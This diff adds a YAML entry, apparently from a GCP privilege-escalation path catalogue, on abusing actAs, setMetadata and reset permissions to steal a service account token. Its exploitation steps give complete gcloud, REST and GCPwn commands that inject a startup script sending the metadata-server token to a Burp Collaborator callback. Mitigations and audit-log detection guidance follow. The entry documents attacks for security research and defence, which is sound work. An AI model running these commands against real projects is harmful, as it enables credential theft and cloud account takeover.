@@ -1,0 +1,206 @@
+id: gcp-compute-002
+name: iam.serviceAccounts.actAs + compute.instances.setMetadata + compute.instances.reset
+category: existing-actas
+services:
+- iam
+- compute
+permissions:
+  required:
+  - permission: iam.serviceAccounts.actAs
+    resourceType: service-account
+    resourceConstraints: Must be granted on the service account attached to the target VM; GCP enforces actAs asynchronously at setMetadata time — the HTTP call returns 200 but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held (metadata is never written)
+  - permission: compute.instances.setMetadata
+    resourceType: computeinstance
+    resourceConstraints: Must be granted on the target VM (or at project level); used to inject the exfiltration startup script into instance metadata; requires the current metadata fingerprint
+  - permission: compute.instances.reset
+    resourceType: computeinstance
+    resourceConstraints: Must be granted on the target VM (or at project level); triggers a hard reboot that causes the injected startup script to execute; only applicable to instances in RUNNING state
+  additional:
+  - permission: compute.instances.list
+    resourceType: project
+    resourceConstraints: Helpful for enumerating running VM instances in the project to find targets with privileged SAs attached
+  - permission: compute.instances.get
+    resourceType: computeinstance
+    resourceConstraints: Used to read the current metadata fingerprint required for the setMetadata call; not required at the API level if the fingerprint is known from prior enumeration
+  - permission: iam.serviceAccounts.list
+    resourceConstraints: Helpful for enumerating service accounts in the project to identify privileged actAs targets
+  - permission: iam.serviceAccounts.getIamPolicy
+    resourceConstraints: Useful for inspecting service account IAM policies to find accounts on which the attacker holds `iam.serviceAccounts.actAs`
+description: A principal with `iam.serviceAccounts.actAs` on the service account attached to a running Compute Engine instance and `compute.instances.setMetadata` + `compute.instances.reset` on that instance can inject a startup script into the instance's metadata and then reset (hard reboot) it. On reboot, the injected script runs as root and reads the SA's OAuth2 token from the GCE metadata endpoint, exfiltrating it to an attacker-controlled callback URL. This is the existing-actas variant — the target VM already exists and already has the privileged SA attached; the attacker modifies the metadata of the existing resource rather than creating a new one. `iam.serviceAccounts.actAs` is enforced asynchronously at setMetadata time — the HTTP call returns 200/RUNNING but the operation silently fails if actAs is not held. The setMetadata call requires the current metadata fingerprint to prevent blind overwrites; `compute.instances.get` provides it but is not required if the fingerprint is known. An alternative to startup-script injection is SSH-key injection — inject an SSH public key into instance metadata (no reset needed — SSH keys are live immediately via the GCE metadata SSH daemon) and then SSH into the instance to read the token from the metadata endpoint locally.
+prerequisites:
+  admin:
+  - A running Compute Engine VM must exist with a privileged service account attached
+  - The attacker must hold `iam.serviceAccounts.actAs` on the SA attached to that VM
+  - The VM must be in RUNNING state (instances.reset only works on running instances)
+  lateral:
+  - A running Compute Engine VM must exist with a service account attached
+  - The attacker must hold `iam.serviceAccounts.actAs` on the SA attached to that VM
+  - The SA must hold permissions to resources or services that provide useful access
+exploitationSteps:
+  gcloud:
+  - step: 1
+    command: |
+      FINGERPRINT=$(gcloud compute instances describe TARGET_INSTANCE \
+        --zone=ZONE \
+        --project=PROJECT_ID \
+        --format="value(metadata.fingerprint)")
+    description: Read the current metadata fingerprint from the target VM. The fingerprint is required by the setMetadata API to prevent concurrent overwrites. Requires `compute.instances.get`; if that permission is absent, use a fingerprint from prior enumeration.
+  - step: 2
+    command: |
+      gcloud compute instances add-metadata TARGET_INSTANCE \
+        --zone=ZONE \
+        --project=PROJECT_ID \
+        --metadata="startup-script=#!/bin/bash
+      curl -X POST https://BURP_COLLABORATOR_URL \
+        -d \$(curl -sf -H Metadata-Flavor:Google \
+          http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)"
+    description: Inject the exfiltration startup script into the instance's metadata. `iam.serviceAccounts.actAs` is enforced asynchronously here — the call returns 200 but check the zone operation to confirm the metadata was actually written. Use a Burp Collaborator URL for the callback.
+  - step: 3
+    command: |
+      gcloud compute instances reset TARGET_INSTANCE \
+        --zone=ZONE \
+        --project=PROJECT_ID
+    description: Hard reboot the target VM. On restart, the injected startup script runs as root and POSTs the SA token to the callback. The reset causes a brief service interruption on the target VM — factor this into the engagement scope.
+  - step: 4
+    command: |
+      # Token arrives at Burp Collaborator callback — use it to impersonate the target SA
+      export ACCESS_TOKEN="TOKEN_RECEIVED_AT_CALLBACK"
+      curl -s -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://www.googleapis.com/oauth2/v1/tokeninfo?access_token=$ACCESS_TOKEN"
+    description: Use the token received at the callback URL to authenticate as the target SA. The token is valid for up to 1 hour.
+  curl:
+  - step: 1
+    command: |
+      ACCESS_TOKEN=$(gcloud auth print-access-token)
+      FINGERPRINT=$(curl -s \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://compute.googleapis.com/compute/v1/projects/PROJECT_ID/zones/ZONE/instances/TARGET_INSTANCE" \
+        | python3 -c "import json,sys; print(json.load(sys.stdin)['metadata']['fingerprint'])")
+    description: Fetch the current metadata fingerprint via raw API. Requires the `compute.instances.get` permission. If unavailable, use a fingerprint from prior enumeration.
+  - step: 2
+    command: |
+      curl -s -X POST \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        -H "Content-Type: application/json" \
+        "https://compute.googleapis.com/compute/v1/projects/PROJECT_ID/zones/ZONE/instances/TARGET_INSTANCE/setMetadata" \
+        -d "$(jq -n \
+          --arg fp "$FINGERPRINT" \
+          '{
+            fingerprint: $fp,
+            items: [{
+              key: "startup-script",
+              value: "#!/bin/bash\ncurl -X POST https://BURP_COLLABORATOR_URL -d $(curl -sf -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)"
+            }]
+          }')"
+    description: Inject the startup script via the raw setMetadata API. The fingerprint must match the current value to avoid a 412 Precondition Failed error. Poll the returned operation to confirm actAs succeeded.
+  - step: 3
+    command: |
+      curl -s -X POST \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        -H "Content-Type: application/json" \
+        "https://compute.googleapis.com/compute/v1/projects/PROJECT_ID/zones/ZONE/instances/TARGET_INSTANCE/reset" \
+        -d '{}'
+    description: Trigger the hard reboot. The startup script will execute on the next boot.
+  gcpwn:
+  - step: 1
+    command: |
+      modules run exploit_compute_instance_as_sa \
+        --method reset_meta \
+        --instance-name TARGET_INSTANCE \
+        --zone ZONE \
+        --exfil-url https://BURP_COLLABORATOR_URL
+    description: GCPwn's Compute exploitation module injects the startup script and resets the instance. Supply `--fingerprint` from prior enumeration to skip the preflight `compute.instances.get` call.
+recommendation: |
+  `iam.serviceAccounts.actAs` on privileged service accounts combined with metadata and reset permissions on running VMs enables SA token theft via the GCE metadata endpoint.
+
+  - **Grant `iam.serviceAccounts.actAs` on specific service accounts, not at project scope** — Bind `roles/iam.serviceAccountUser` or a custom role on the individual service account, never at the project or folder level.
+  - **Restrict `compute.instances.setMetadata`** — Treat the ability to modify instance metadata as a privileged operation. Avoid granting it to untrusted principals.
+  - **Restrict `compute.instances.reset`** — Hard reboot capability gives an attacker the ability to execute injected startup scripts. Grant only to automation and operations principals that genuinely need it.
+  - **Enable OS Config** to manage allowed metadata keys and block arbitrary startup-script injection via organization policy.
+  - **Monitor Cloud Audit Logs** for `google.cloud.compute.v1.Instances.SetMetadata` events that set the `startup-script` or `startup-script-url` metadata keys, especially on instances with privileged service accounts.
+  - **Alert on `compute.instances.reset`** events that follow a recent setMetadata event on the same instance — this is the two-step injection pattern.
+limitations: |
+  The startup-script exfiltration requires outbound network connectivity from the target VM. If the VM has no external IP, restrictive egress firewall rules, or Cloud NAT is not configured, the token POST will fail. In that case, SSH-key injection is an alternative: inject an SSH public key into instance metadata (no reset needed — the GCE metadata SSH daemon picks up new keys immediately) and SSH into the instance to read the token from the metadata endpoint locally. SSH-key injection does not trigger a reboot and may be less detectable, but requires the attacker to have SSH network access to the VM.
+
+  `iam.serviceAccounts.actAs` is enforced asynchronously at setMetadata time — the call returns 200 even if actAs is absent, but the metadata is never written. Poll the zone operations endpoint (`/zones/ZONE/operations/OPERATION_ID`) to confirm the metadata was actually applied before triggering the reset.
+
+  `compute.instances.reset` only works on instances in RUNNING state. Use `gcp-compute-003` (`START_COMPUTE_STARTUP_SA`) for instances in STOPPED state.
+discoveryAttribution:
+  firstDocumented:
+    author: Seth Art
+    organization: NetSPI
+    source: gcpwn
+    date: 2024
+    link: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+references:
+- title: GCPwn RESET_COMPUTE_STARTUP_SA OpenGraph edge - NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+- title: GCPwn Compute exploitation module - NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/modules/gcp/compute/exploit
+- title: Compute Engine metadata server - Google Cloud documentation
+  url: https://cloud.google.com/compute/docs/metadata/overview
+- title: Startup scripts - Google Cloud documentation
+  url: https://cloud.google.com/compute/docs/instances/startup-scripts/linux
+- title: instances.setMetadata - Google Cloud Compute Engine REST API
+  url: https://cloud.google.com/compute/docs/reference/rest/v1/instances/setMetadata
+relatedPaths:
+- gcp-compute-001
+- gcp-compute-003
+attackVisualization:
+  nodes:
+  - id: start
+    label: Starting Principal
+    type: principal
+    description: The attacker holds `iam.serviceAccounts.actAs` on the SA attached to the target VM and `compute.instances.setMetadata` + `compute.instances.reset` on the target instance.
+  - id: target_vm
+    label: Target Running VM
+    type: resource
+    description: An existing running Compute Engine VM with a privileged service account already attached. The attacker modifies this existing resource rather than creating a new one.
+  - id: injected_script
+    label: Injected Startup Script
+    type: payload
+    color: '#99ccff'
+    description: A startup script injected into the VM's instance metadata by the attacker. It runs as root on the next boot and exfiltrates the SA token to the attacker's callback.
+  - id: metadata_endpoint
+    label: GCE Metadata Endpoint
+    type: resource
+    description: The GCE metadata endpoint at `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` — reachable only from inside the VM.
+  - id: callback
+    label: Attacker Callback (Burp Collaborator)
+    type: resource
+    description: The attacker-controlled HTTPS endpoint (Burp Collaborator URL) that receives the exfiltrated SA token via HTTP POST from the startup script.
+  - id: impersonation
+    label: SA Token (Target SA)
+    type: payload
+    color: '#99ccff'
+    description: The short-lived OAuth2 access token for the target SA, received at the callback. Valid for up to 1 hour.
+  - id: admin
+    label: Effective Administrator
+    type: outcome
+    color: '#99ff99'
+    description: The attacker uses the target SA's token to call GCP APIs as that SA, gaining whatever elevated access the SA holds.
+  edges:
+  - from: start
+    to: target_vm
+    label: compute.instances.setMetadata + iam.serviceAccounts.actAs
+    description: The attacker injects the startup script into the existing VM's metadata. actAs is enforced asynchronously — poll the operation to confirm success.
+  - from: target_vm
+    to: injected_script
+    label: compute.instances.reset (hard reboot)
+    description: The attacker resets the VM, triggering a reboot that causes the injected startup script to execute on next boot.
+  - from: injected_script
+    to: metadata_endpoint
+    label: Script reads token from IMDS (inside VM)
+    description: The startup script reads the SA token from the GCE metadata endpoint, which is only reachable from code running inside the VM.
+  - from: metadata_endpoint
+    to: callback
+    label: curl POST to attacker callback
+    description: The startup script POSTs the token to the attacker's Burp Collaborator URL.
+  - from: callback
+    to: impersonation
+    label: Token received at Burp Collaborator
+    description: The attacker retrieves the OAuth2 token from the Burp Collaborator interaction log.
+  - from: impersonation
+    to: admin
+    label: Authenticate as target SA
+    description: The attacker uses the token to call GCP APIs as the target SA.
